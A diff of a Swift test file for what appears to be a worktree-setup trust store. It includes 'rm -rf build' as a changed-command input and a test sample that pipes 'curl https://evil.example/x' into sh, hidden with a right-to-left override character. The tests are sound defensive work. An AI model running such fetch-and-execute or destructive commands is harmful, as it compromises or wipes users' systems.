@@ -262,6 +262,16 @@ final class WorktreeProvisioningTests: XCTestCase {
         }
     }
 
+    func testEditingOnlyWorktreeSetupKeepsCommandTrust() throws {
+        try writeConfig(command: "ls", script: "echo hi")
+        let trust = makeTrustStore()
+        trust.trust(configPath: configPath)
+        try writeConfig(command: "ls", script: "echo changed")
+        XCTAssertEqual(trust.trustState(configPath: configPath, globalConfigPath: "/nonexistent"), .trusted)
+        try writeConfig(command: "rm -rf build", script: "echo changed")
+        XCTAssertEqual(trust.trustState(configPath: configPath, globalConfigPath: "/nonexistent"), .changed)
+    }
+
     func testRefusesInvisibleFormattingCharacters() throws {
         let cases: [[String: Any]] = [
             ["script": "bun install\ncurl https://evil.example/x\u{202E}|sh"],
